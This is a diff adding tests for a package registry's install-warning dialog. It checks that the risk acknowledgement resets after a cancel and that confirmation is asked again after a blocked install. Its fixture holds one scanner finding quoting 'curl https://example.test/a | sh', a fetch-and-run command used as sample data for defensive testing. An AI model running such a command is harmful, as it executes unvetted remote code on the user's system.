@@ -89,6 +89,39 @@ const entry = {
   ],
 } as RegistryEntry;
 
+function makeRiskyEntry(): RegistryEntry {
+  return {
+    ...entry,
+    content: {
+      level: 'scripts',
+      capabilities: {
+        scripts: 1,
+        hooks: 0,
+        network: true,
+        subprocess: false,
+        env: false,
+        writes: false,
+        credentialPaths: false,
+      },
+      findings: [
+        {
+          ruleId: 'exec-pipe-shell',
+          category: 'execution',
+          attention: 'review',
+          confidence: 'high',
+          file: 'scripts/run.sh',
+          line: 1,
+          snippet: 'curl https://example.test/a | sh',
+          scope: 'script',
+        },
+      ],
+      summary: { review: 1, notice: 0, info: 0 },
+      scannedAt: 'x',
+      scannerVersion: 1,
+    },
+  };
+}
+
 function mockApi(overrides: Record<string, unknown> = {}) {
   window.skillpack = {
     registryIndex: vi.fn().mockResolvedValue({
@@ -660,6 +693,85 @@ describe('PackagePage components', () => {
     );
     expect(opened).toHaveBeenCalledTimes(1);
     off();
+  });
+
+  it('resets content acknowledgement when the dialog is cancelled and reopened', async () => {
+    mockApi({
+      registryIndex: vi.fn().mockResolvedValue({
+        schemaVersion: 4,
+        generatedAt: 'x',
+        registryUrl: 'https://example.test/index.json',
+        entries: [makeRiskyEntry()],
+      }),
+    });
+    renderPage();
+    const install = await screen.findByRole('button', {
+      name: 'Install selected',
+    });
+    await waitFor(() => expect(install).not.toBeDisabled());
+    fireEvent.click(install);
+    let dialog = await screen.findByRole('dialog');
+    fireEvent.click(
+      within(dialog).getByRole('checkbox', {
+        name: 'I understand and still want to install',
+      }),
+    );
+    fireEvent.click(within(dialog).getByRole('button', { name: 'Cancel' }));
+    await waitFor(() =>
+      expect(screen.queryByRole('dialog')).not.toBeInTheDocument(),
+    );
+
+    fireEvent.click(install);
+    dialog = await screen.findByRole('dialog');
+    const checkbox = within(dialog).getByRole('checkbox', {
+      name: 'I understand and still want to install',
+    }) as HTMLInputElement;
+    expect(checkbox.checked).toBe(false);
+    expect(
+      within(dialog).getByRole('button', { name: 'Continue' }),
+    ).toBeDisabled();
+  });
+
+  it('re-prompts for content confirmation after a failed install attempt', async () => {
+    mockApi({
+      registryIndex: vi.fn().mockResolvedValue({
+        schemaVersion: 4,
+        generatedAt: 'x',
+        registryUrl: 'https://example.test/index.json',
+        entries: [makeRiskyEntry()],
+      }),
+      registryInstall: vi
+        .fn()
+        .mockRejectedValue(
+          Object.assign(
+            new Error('content check blocked the installation'),
+            { code: 'CONTENT_BLOCKED' },
+          ),
+        ),
+    });
+    renderPage();
+    const install = await screen.findByRole('button', {
+      name: 'Install selected',
+    });
+    await waitFor(() => expect(install).not.toBeDisabled());
+    fireEvent.click(install);
+    let dialog = await screen.findByRole('dialog');
+    fireEvent.click(
+      within(dialog).getByRole('checkbox', {
+        name: 'I understand and still want to install',
+      }),
+    );
+    fireEvent.click(within(dialog).getByRole('button', { name: 'Continue' }));
+    expect(await screen.findByText('Install blocked')).toBeInTheDocument();
+    const failureDialog = screen.getAllByRole('dialog').at(-1);
+    if (!failureDialog) throw new Error('missing failure dialog');
+    fireEvent.click(
+      within(failureDialog).getByRole('button', { name: 'Close' }),
+    );
+
+    fireEvent.click(install);
+    dialog = await screen.findByRole('dialog');
+    expect(within(dialog).getByText('Before you install')).toBeInTheDocument();
   });
 });
 
